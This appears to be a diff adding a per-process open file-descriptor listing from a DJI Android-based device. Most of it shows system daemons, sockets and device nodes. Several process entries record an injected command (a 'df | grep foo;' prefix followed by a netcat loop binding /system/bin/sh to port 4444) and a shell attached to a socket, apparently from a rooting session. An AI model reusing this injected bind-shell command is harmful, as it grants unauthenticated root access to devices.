@@ -1,0 +1,202 @@
+===== PID 1 /init 
+lrwx------ 1 root root 64 2026-11-12 12:11 10 -> socket:[2398]
+lrwx------ 1 root root 64 2026-11-12 12:11 4 -> socket:[3300]
+lrwx------ 1 root root 64 2026-11-12 12:11 6 -> socket:[3301]
+lrwx------ 1 root root 64 2026-11-12 12:11 7 -> socket:[3302]
+lrwx------ 1 root root 64 2026-11-12 12:11 8 -> socket:[2387]
+lrwx------ 1 root root 64 2026-11-12 12:11 9 -> socket:[2396]
+===== PID 1062 /system/bin/dji_charger 
+lrwx------ 1 root root 64 2026-11-12 12:11 3 -> socket:[9134]
+lrwx------ 1 root root 64 2026-11-12 12:11 7 -> socket:[9135]
+===== PID 1097 /system/bin/dji_arhome 
+lrwx------ 1 root root 64 2026-11-12 12:11 14 -> /dev/dji_display
+l-wx------ 1 root root 64 2026-11-12 12:11 16 -> /tmp/ewplatform-cmd-dji_arhome
+lrwx------ 1 root root 64 2026-11-12 12:11 3 -> socket:[12848]
+lrwx------ 1 root root 64 2026-11-12 12:11 7 -> socket:[12849]
+===== PID 1720 /system/bin/sys_perf_monitor 
+lrwx------ 1 root root 64 2026-11-12 12:11 4 -> socket:[15817]
+===== PID 1872 sh -c busybox df | grep foo;(for b in /system/xbin/busybox /system/bin/busybox; do [ -x $b ] && $b nc -ll -p 4444 -e /system/bin/sh; done; while [ -x /system/bin/toybox ]; do /system/bin/toybox nc -l -p 4444 -e /system/bin/sh; sleep 1; done &) 
+lrwx------ 1 root root 64 2026-11-12 12:11 7 -> socket:[11821]
+===== PID 1875 sh -c busybox df | grep foo;(for b in /system/xbin/busybox /system/bin/busybox; do [ -x $b ] && $b nc -ll -p 4444 -e /system/bin/sh; done; while [ -x /system/bin/toybox ]; do /system/bin/toybox nc -l -p 4444 -e /system/bin/sh; sleep 1; done &) 
+lrwx------ 1 root root 64 2026-11-12 12:11 7 -> socket:[11821]
+===== PID 1876 /system/xbin/busybox nc -ll -p 4444 -e /system/bin/sh 
+lrwx------ 1 root root 64 2026-11-12 12:11 4 -> socket:[18019]
+lrwx------ 1 root root 64 2026-11-12 12:11 7 -> socket:[11821]
+===== PID 2381 /system/bin/sh 
+lrwx------ 1 root root 64 2026-11-12 12:11 0 -> socket:[32561]
+lrwx------ 1 root root 64 2026-11-12 12:11 1 -> socket:[32561]
+lrwx------ 1 root root 64 2026-11-12 12:11 7 -> socket:[11821]
+===== PID 304 /init subcontext u:r:vendor_init:s0 9 
+lrwx------ 1 root root 64 2026-11-12 12:11 9 -> socket:[2397]
+===== PID 305 /init subcontext u:r:vendor_init:s0 10 
+lrwx------ 1 root root 64 2026-11-12 12:11 10 -> socket:[2399]
+===== PID 306 /system/bin/logd 
+lrwx------ 1 root root 64 2026-11-12 12:11 11 -> socket:[1666]
+lrwx------ 1 root root 64 2026-11-12 12:11 12 -> socket:[1671]
+lrwx------ 1 root root 64 2026-11-12 12:11 13 -> socket:[1674]
+lrwx------ 1 root root 64 2026-11-12 12:11 19 -> socket:[319]
+lrwx------ 1 root root 64 2026-11-12 12:11 21 -> socket:[3373]
+lrwx------ 1 root root 64 2026-11-12 12:11 23 -> socket:[10399]
+lrwx------ 1 root root 64 2026-11-12 12:11 24 -> socket:[3897]
+lrwx------ 1 root root 64 2026-11-12 12:11 25 -> socket:[10428]
+===== PID 307 /system/bin/dji_sdrs_agent 
+lrwx------ 1 root root 64 2026-11-12 12:11 11 -> /data/dji_sdrs_agent_pm_data.txt
+lrwx------ 1 root root 64 2026-11-12 12:11 12 -> /data/dji_sdrs_agent_pm_hash.txt
+lrwx------ 1 root root 64 2026-11-12 12:11 13 -> /data/dji_sdrs_agent_pm_recovery.txt
+lrwx------ 1 root root 64 2026-11-12 12:11 14 -> socket:[3698]
+lrwx------ 1 root root 64 2026-11-12 12:11 15 -> /dev/ttyS1
+lrwx------ 1 root root 64 2026-11-12 12:11 17 -> socket:[3012]
+lrwx------ 1 root root 64 2026-11-12 12:11 26 -> /dev/bus/usb/002/002
+lrwx------ 1 root root 64 2026-11-12 12:11 27 -> socket:[12310]
+lrwx------ 1 root root 64 2026-11-12 12:11 3 -> socket:[566]
+lrwx------ 1 root root 64 2026-11-12 12:11 7 -> socket:[1977]
+===== PID 310 /system/bin/servicemanager 
+lrwx------ 1 system system 64 2026-11-12 12:11 4 -> socket:[3354]
+lrwx------ 1 system system 64 2026-11-12 12:11 6 -> socket:[2691]
+===== PID 311 /system/bin/vold --blkid_context=u:r:blkid:s0 --blkid_untrusted_context=u:r:blkid_untrusted:s0 --fsck_context=u:r:fsck:s0 --fsck_untrusted_context=u:r:fsck_untrusted:s0 
+lrwx------ 1 root reserved_disk 64 2026-11-12 12:11 11 -> socket:[305]
+lrwx------ 1 root reserved_disk 64 2026-11-12 12:11 12 -> socket:[2692]
+lrwx------ 1 root reserved_disk 64 2026-11-12 12:11 3 -> socket:[1764]
+lrwx------ 1 root reserved_disk 64 2026-11-12 12:11 5 -> socket:[11882]
+===== PID 319 /system/bin/hw/android.hardware.configstore@1.1-service 
+lrwx------ 1 system system 64 2026-11-12 12:11 4 -> socket:[2657]
+===== PID 320 /system/bin/netd 
+lrwx------ 1 root root 64 2026-11-12 12:11 11 -> socket:[3350]
+lrwx------ 1 root root 64 2026-11-12 12:11 12 -> socket:[3363]
+lrwx------ 1 root root 64 2026-11-12 12:11 13 -> socket:[3366]
+lrwx------ 1 root root 64 2026-11-12 12:11 14 -> socket:[3370]
+lrwx------ 1 root root 64 2026-11-12 12:11 15 -> socket:[8234]
+lrwx------ 1 root root 64 2026-11-12 12:11 20 -> socket:[8238]
+lrwx------ 1 root root 64 2026-11-12 12:11 24 -> socket:[8240]
+lrwx------ 1 root root 64 2026-11-12 12:11 27 -> socket:[8242]
+lrwx------ 1 root root 64 2026-11-12 12:11 28 -> socket:[8243]
+lrwx------ 1 root root 64 2026-11-12 12:11 3 -> socket:[431]
+lrwx------ 1 root root 64 2026-11-12 12:11 4 -> socket:[8232]
+===== PID 322 /system/bin/usb_bulk_raw 
+lrwx------ 1 root root 64 2026-11-12 12:11 3 -> /dev/usb-ffs/bulk/ep0
+===== PID 323 /system/bin/usb_bulk_raw 4 
+lrwx------ 1 root root 64 2026-11-12 12:11 3 -> /dev/usb-ffs/bulk4/ep0
+===== PID 324 /system/bin/usb_bulk_raw 5 
+lrwx------ 1 root root 64 2026-11-12 12:11 3 -> /dev/usb-ffs/bulk5/ep0
+===== PID 325 /system/bin/usb_bulk_raw 6 
+lrwx------ 1 root root 64 2026-11-12 12:11 3 -> /dev/usb-ffs/bulk6/ep0
+===== PID 326 /system/bin/usb_bulk_raw 1 
+lrwx------ 1 root root 64 2026-11-12 12:11 3 -> /dev/usb-ffs/bulk1/ep0
+===== PID 708 /system/bin/tombstoned 
+lrwx------ 1 tombstoned system 64 2026-11-12 12:11 11 -> socket:[3718]
+lrwx------ 1 tombstoned system 64 2026-11-12 12:11 12 -> socket:[3723]
+lrwx------ 1 tombstoned system 64 2026-11-12 12:11 13 -> socket:[3726]
+lrwx------ 1 tombstoned system 64 2026-11-12 12:11 8 -> socket:[3738]
+===== PID 837 /system/bin/logcat -v threadtime -f /blackbox/system/system.log -r65536 -n5 DUSS85*:I OMX*:I DjiPlayer*:I OmxPlayer*:I DUSS75*:I DUSS7F:I DUSS12*:I DUSS11*:I DUSS5D*:I DUSS52*:I SysMode*:I DUSS5A*:I DUSS70*:I DUSS4A*:I DLNA*:I vold:I VoldClt:D *:E DUSS73:I DUSS80:I wpa_supplicant*:I DUSS53*:I DUSS5C*:I hostapd*:I ENGPC*:I lbluez_app*:I 
+lrwx------ 1 root root 64 2026-11-12 12:11 9 -> socket:[10398]
+===== PID 840 /system/bin/logcat -v threadtime -f /blackbox/system/upgrade.log -r4096 -n7 DUSS63:I FTP:V *:S 
+lrwx------ 1 root root 64 2026-11-12 12:11 9 -> socket:[8518]
+===== PID 849 /system/bin/logcat vold*:I *:S -f /blackbox/system/vold.log -r4096 -n4 
+lrwx------ 1 root root 64 2026-11-12 12:11 9 -> socket:[11517]
+===== PID 872 /system/bin/dji_config_store 
+lrwx------ 1 root root 64 2026-11-12 12:11 3 -> socket:[11646]
+lrwx------ 1 root root 64 2026-11-12 12:11 7 -> socket:[11649]
+===== PID 874 /system/bin/dji_blackbox -v 2 
+lrwx------ 1 root root 64 2026-11-12 12:11 12 -> socket:[11834]
+lrwx------ 1 root root 64 2026-11-12 12:11 4 -> socket:[8595]
+lrwx------ 1 root root 64 2026-11-12 12:11 7 -> socket:[11821]
+===== PID 876 /system/bin/dji_sys 
+lrwx------ 1 root root 64 2026-11-12 12:11 100 -> /blackbox/system/sys_perf/1/dji_sys_ktop.log
+lrwx------ 1 root root 64 2026-11-12 12:11 12 -> socket:[12246]
+lrwx------ 1 root root 64 2026-11-12 12:11 13 -> socket:[12247]
+lrwx------ 1 root root 64 2026-11-12 12:11 17 -> socket:[12248]
+lr-x------ 1 root root 64 2026-11-12 12:11 18 -> /dev/usb-ffs/bulk4/ep1
+l-wx------ 1 root root 64 2026-11-12 12:11 19 -> /dev/usb-ffs/bulk4/ep2
+lrwx------ 1 root root 64 2026-11-12 12:11 22 -> socket:[12249]
+lrwx------ 1 root root 64 2026-11-12 12:11 23 -> socket:[12250]
+lrwx------ 1 root root 64 2026-11-12 12:11 28 -> /dev/bus/usb/002/002
+lrwx------ 1 root root 64 2026-11-12 12:11 29 -> socket:[9182]
+lrwx------ 1 root root 64 2026-11-12 12:11 3 -> socket:[12343]
+lrwx------ 1 root root 64 2026-11-12 12:11 30 -> /dev/bus/usb/002/002
+lrwx------ 1 root root 64 2026-11-12 12:11 31 -> /dev/bus/usb/002/002
+lrwx------ 1 root root 64 2026-11-12 12:11 35 -> socket:[12253]
+lrwx------ 1 root root 64 2026-11-12 12:11 47 -> socket:[13735]
+lrwx------ 1 root root 64 2026-11-12 12:11 48 -> socket:[13739]
+lrwx------ 1 root root 64 2026-11-12 12:11 49 -> socket:[13746]
+lrwx------ 1 root root 64 2026-11-12 12:11 53 -> socket:[13849]
+lrwx------ 1 root root 64 2026-11-12 12:11 55 -> socket:[14379]
+lrwx------ 1 root root 64 2026-11-12 12:11 56 -> socket:[13868]
+lrwx------ 1 root root 64 2026-11-12 12:11 58 -> socket:[14382]
+lr-x------ 1 root root 64 2026-11-12 12:11 83 -> /dev/dji_kevent
+lrwx------ 1 root root 64 2026-11-12 12:11 84 -> socket:[15637]
+lrwx------ 1 root root 64 2026-11-12 12:11 85 -> socket:[15638]
+lrwx------ 1 root root 64 2026-11-12 12:11 86 -> socket:[15639]
+lrwx------ 1 root root 64 2026-11-12 12:11 87 -> socket:[15640]
+lrwx------ 1 root root 64 2026-11-12 12:11 88 -> socket:[15641]
+lrwx------ 1 root root 64 2026-11-12 12:11 89 -> socket:[15642]
+lrwx------ 1 root root 64 2026-11-12 12:11 90 -> socket:[15643]
+lrwx------ 1 root root 64 2026-11-12 12:11 91 -> socket:[15644]
+lrwx------ 1 root root 64 2026-11-12 12:11 92 -> socket:[15645]
+lrwx------ 1 root root 64 2026-11-12 12:11 93 -> socket:[15646]
+lrwx------ 1 root root 64 2026-11-12 12:11 94 -> socket:[15647]
+lrwx------ 1 root root 64 2026-11-12 12:11 96 -> /dev/ttyS4
+lr-x------ 1 root root 64 2026-11-12 12:11 98 -> /dev/dji_khms
+===== PID 878 /system/bin/dji_glasses -g -f 
+lrwx------ 1 root root 64 2026-11-12 12:11 10 -> socket:[13098]
+lrwx------ 1 root root 64 2026-11-12 12:11 27 -> /dev/dji_display
+lrwx------ 1 root root 64 2026-11-12 12:11 3 -> socket:[13700]
+l-wx------ 1 root root 64 2026-11-12 12:11 39 -> /tmp/ewplatform-cmd-dji_glasses
+lrwx------ 1 root root 64 2026-11-12 12:11 42 -> /dev/dji_c2d
+lrwx------ 1 root root 64 2026-11-12 12:11 43 -> /dev/dji_c2d
+===== PID 880 /system/bin/dji_media_player 
+lrwx------ 1 root root 64 2026-11-12 12:11 4 -> socket:[10913]
+===== PID 882 /system/bin/dji_media_server 
+lrwx------ 1 root root 64 2026-11-12 12:11 10 -> socket:[10947]
+lrwx------ 1 root root 64 2026-11-12 12:11 104 -> /dev/dji_c2d
+lrwx------ 1 root root 64 2026-11-12 12:11 105 -> /dev/dji_c2d
+lrwx------ 1 root root 64 2026-11-12 12:11 144 -> /dev/dji_display
+lrwx------ 1 root root 64 2026-11-12 12:11 170 -> /dev/dji_c2d
+lrwx------ 1 root root 64 2026-11-12 12:11 171 -> /dev/dji_c2d
+lrwx------ 1 root root 64 2026-11-12 12:11 18 -> socket:[8969]
+lrwx------ 1 root root 64 2026-11-12 12:11 23 -> /dev/dji_display
+lrwx------ 1 root root 64 2026-11-12 12:11 3 -> socket:[10924]
+lrwx------ 1 root root 64 2026-11-12 12:11 30 -> /dev/dji_display
+lrwx------ 1 root root 64 2026-11-12 12:11 42 -> /dev/dji_c2d
+lrwx------ 1 root root 64 2026-11-12 12:11 43 -> /dev/dji_c2d
+lrwx------ 1 root root 64 2026-11-12 12:11 52 -> /dev/dji_display
+lrwx------ 1 root root 64 2026-11-12 12:11 62 -> socket:[13401]
+===== PID 884 /system/bin/dji_audio 
+lrwx------ 1 root root 64 2026-11-12 12:11 10 -> socket:[12393]
+lrwx------ 1 root root 64 2026-11-12 12:11 9 -> socket:[12358]
+===== PID 886 /system/bin/dji_wlm 
+lrwx------ 1 root root 64 2026-11-12 12:11 10 -> socket:[11889]
+lrwx------ 1 root root 64 2026-11-12 12:11 11 -> socket:[11890]
+lrwx------ 1 root root 64 2026-11-12 12:11 12 -> socket:[12578]
+lrwx------ 1 root root 64 2026-11-12 12:11 3 -> socket:[11877]
+lrwx------ 1 root root 64 2026-11-12 12:11 4 -> socket:[11881]
+lrwx------ 1 root root 64 2026-11-12 12:11 5 -> socket:[11885]
+lrwx------ 1 root root 64 2026-11-12 12:11 6 -> socket:[11886]
+===== PID 924 /system/bin/dji_gfsk_agent 
+lrwx------ 1 root root 64 2026-11-12 12:11 12 -> socket:[9142]
+lrwx------ 1 root root 64 2026-11-12 12:11 13 -> socket:[12105]
+lrwx------ 1 root root 64 2026-11-12 12:11 14 -> socket:[12107]
+lrwx------ 1 root root 64 2026-11-12 12:11 3 -> socket:[8965]
+===== PID 940 /system/bin/dji_sec 
+lrwx------ 1 root root 64 2026-11-12 12:11 10 -> socket:[12410]
+lrwx------ 1 root root 64 2026-11-12 12:11 12 -> socket:[12402]
+lrwx------ 1 root root 64 2026-11-12 12:11 13 -> socket:[12405]
+lrwx------ 1 root root 64 2026-11-12 12:11 14 -> socket:[12513]
+lrwx------ 1 root root 64 2026-11-12 12:11 15 -> socket:[12519]
+lrwx------ 1 root root 64 2026-11-12 12:11 3 -> socket:[12374]
+lrwx------ 1 root root 64 2026-11-12 12:11 7 -> socket:[12376]
+===== PID 944 /system/bin/dji_upgrade -j /system/etc/upgrade.json -l DUSS63 
+lrwx------ 1 root root 64 2026-11-12 12:11 10 -> socket:[15540]
+lrwx------ 1 root root 64 2026-11-12 12:11 11 -> socket:[15543]
+lrwx------ 1 root root 64 2026-11-12 12:11 15 -> socket:[15600]
+lrwx------ 1 root root 64 2026-11-12 12:11 3 -> socket:[11125]
+lrwx------ 1 root root 64 2026-11-12 12:11 7 -> socket:[15418]
+lrwx------ 1 root root 64 2026-11-12 12:11 8 -> socket:[15423]
+lrwx------ 1 root root 64 2026-11-12 12:11 9 -> socket:[15436]
+===== PID 960 /system/bin/dji_agent 
+lrwx------ 1 root root 64 2026-11-12 12:11 3 -> socket:[9108]
+===== PID 969 /system/bin/dji_amt 
+lrwx------ 1 root root 64 2026-11-12 12:11 3 -> socket:[9087]
+lrwx------ 1 root root 64 2026-11-12 12:11 7 -> socket:[9088]
+===== PID 973 /system/bin/dji_ftpd 
+lrwx------ 1 root root 64 2026-11-12 12:11 3 -> socket:[11879]
+lrwx------ 1 root root 64 2026-11-12 12:11 4 -> socket:[11880]
